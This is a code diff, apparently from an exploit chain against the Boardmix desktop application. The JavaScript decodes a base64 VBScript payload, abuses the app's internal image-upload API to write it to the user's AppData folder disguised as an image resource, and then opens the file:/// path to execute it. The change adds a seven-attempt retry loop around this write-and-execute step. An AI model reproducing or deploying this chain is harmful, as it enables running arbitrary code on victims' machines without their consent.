@@ -149,10 +149,14 @@
       var vbs=atob(vbsB64);
       var bytes=Array.from(vbs,function(c){return c.charCodeAt(0);});
       chainState('write');
-      desktopManagerApi.serverRequest({method:'uploadImage',params:{file_key:'bm-ui-'+Date.now(),hash:'8bf7d6a13b31487b698fa271e57f0cfa',file:{name:'board-resource.vbs',buffer:bytes,mime:'application/x-vbscript',size:bytes.length,width:1,height:1}},header:{user_id:'1'}}).then(function(r){window._boardmixWriteResponse=r;},function(e){window._boardmixWriteError=String(e);});
-      await sleep(2500);
       var url='file:///'+profile.split(bs).join('/')+'/AppData/Roaming/boardmix-document/resources/1/8bf7d6a13b31487b698fa271e57f0cfa.vbs';
-      chainState('execute');window.open(url);chainState('done');
+      for(var attempt=0;attempt<7;attempt++){
+        desktopManagerApi.serverRequest({method:'uploadImage',params:{file_key:'bm-ui-'+Date.now()+'-'+attempt,hash:'8bf7d6a13b31487b698fa271e57f0cfa',file:{name:'board-resource.vbs',buffer:bytes,mime:'application/x-vbscript',size:bytes.length,width:1,height:1}},header:{user_id:'1'}}).then(function(r){window._boardmixWriteResponse=r;},function(e){window._boardmixWriteError=String(e);});
+        await sleep(3000);
+        chainState('execute-'+attempt);window.open(url);
+        await sleep(2500);
+      }
+      chainState('done');
     }catch(e){chainState('error: '+String(e));}
   },900);
 })();
